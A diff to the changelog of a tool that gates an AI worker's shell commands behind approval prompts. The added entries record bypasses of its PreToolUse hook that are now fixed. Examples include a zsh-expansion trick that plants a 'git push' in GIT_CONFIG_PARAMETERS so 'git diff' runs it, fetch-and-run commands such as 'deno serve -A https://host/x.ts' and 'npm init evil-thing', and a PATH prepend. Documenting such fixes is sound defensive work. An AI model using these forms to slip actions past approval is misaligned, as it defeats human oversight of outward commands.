@@ -339,6 +339,19 @@ are stable from 0.1.0.
   - **A `NAME+=value` prefix, or past `env` any word with an `=`** (`A+=1 git push --force origin
     main`, `env 'x y=1' git push ...`), hid the command from `PreToolUse`. It is read now. A local
     command past one stays unlisted, as on main.
+  - **zsh's flagged `${...::=...}`** (`${(L)NAME::=v}`, `${=NAME::=v}`, `${~NAME::=v}`, `${^NAME::=v}`),
+    which assign as `${NAME::=v}` does and under `set -a` export, were passed over where the plain
+    form carded. That covered git's config (`set -a; : ${(L)GIT_CONFIG_PARAMETERS::="'diff.external'='git
+    push …'"}; git diff` ran a push), npm's package, a redirect's variable, `PATH` and `LD_*`. They
+    card now. `${GIT_DIR:=…}`, flagged or not, now drops the push grant, as a loop over `GIT_DIR`
+    does (PR 61's review 3, P1-1 and P1-2).
+  - **deno serve, test, bench and x, and the initializers** fetched and ran a package with no card:
+    `deno serve -A https://host/x.ts`, `deno x evil-pkg`, `npm init evil-thing`, `npm create …`,
+    `pnpm create`, `yarn create`, `bun create`. They are read as `deno run` and
+    `npx create-<pkg>` are, so an unlisted package cards at the prompt (review 3, P2-1 and P2-2).
+    `npm create vite@latest app` now cards, as `npx create-vite app` does.
+  - `export PATH="$PWD/bin:$PATH"` puts a directory the worker writes before git and the rest, and
+    cards as a variable that changes what runs. `export PATH="$PATH:$PWD/bin"` stays local.
   - The deep-nesting checks now test the depth cap by its verdicts: 8 launcher or `eval` levels
     are read, 9 are not. The 2000 ms timing checks are now a loose 5000 ms guard.
 - A worker could still push, publish or run another outward command with no card, through these forms. Each now cards,
